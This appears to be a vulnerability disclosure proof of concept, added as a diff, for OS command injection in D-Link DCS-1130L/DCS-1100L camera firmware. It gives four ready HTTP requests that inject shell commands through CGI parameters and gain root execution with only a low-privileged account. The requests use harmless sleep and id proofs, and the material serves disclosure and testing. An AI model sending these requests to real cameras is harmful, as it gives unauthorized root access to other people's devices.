@@ -1,0 +1,70 @@
+================================================================================
+D-Link DCS-1130L / DCS-1100L v1.08.8707 - OS command injection in the CGI
+parameter framework (CWE-78).
+
+================================================================================
+
+Precondition: any valid web account (the low-privileged "Users" group is enough).
+Replace <device> with the camera address and <base64(user:password)> with the
+Base64 encoding of "user:password" (the same credentials a browser would use).
+
+--------------------------------------------------------------------------------
+1) Timing oracle - proves that the injected command is executed
+--------------------------------------------------------------------------------
+
+GET /users/verify.cgi?a=%24(sleep%204) HTTP/1.1
+Host: <device>
+Authorization: Basic <base64(user:password)>
+Connection: close
+
+Expected: the response arrives after ~4 seconds (baseline without the payload:
+~0.2 seconds). "%24" is "$", so the device evaluates
+  a="$(sleep 4)"
+and the shell runs "sleep 4".
+
+--------------------------------------------------------------------------------
+2) Root-level side effect - proves execution with uid 0
+--------------------------------------------------------------------------------
+
+GET /users/verify.cgi?x=%24(id%3E/tmp/proof_guest) HTTP/1.1
+Host: <device>
+Authorization: Basic <base64(user:password)>
+Connection: close
+
+Expected: the device creates /tmp/proof_guest containing "uid=0 gid=0".
+Check on the device:  cat /tmp/proof_guest
+
+--------------------------------------------------------------------------------
+3) Same defect through the POST body
+--------------------------------------------------------------------------------
+
+POST /users/verify.cgi HTTP/1.1
+Host: <device>
+Authorization: Basic <base64(user:password)>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 13
+Connection: close
+
+a=$(sleep 4)
+
+Expected: response delayed by ~4 seconds.
+
+--------------------------------------------------------------------------------
+4) Administrator endpoint using the same framework sink
+--------------------------------------------------------------------------------
+
+GET /cgi/admin/rs485.cgi?id=%24(id%3E/tmp/proof_admin)&baudrate=3 HTTP/1.1
+Host: <device>
+Authorization: Basic <base64(admin:password)>
+Connection: close
+
+Expected: /tmp/proof_admin created with content "uid=0 gid=0".
+
+--------------------------------------------------------------------------------
+Notes
+--------------------------------------------------------------------------------
+* The 400/500 status codes returned by some of these handlers are the normal answer
+  of a GET-only information CGI when parameters are supplied; they do not indicate
+  that the injection failed.
+* Affected framework files: /var/www/cgiMain.sh and /var/www/infMain.sh; the
+  unescaped helper is /bin/urlDecode.
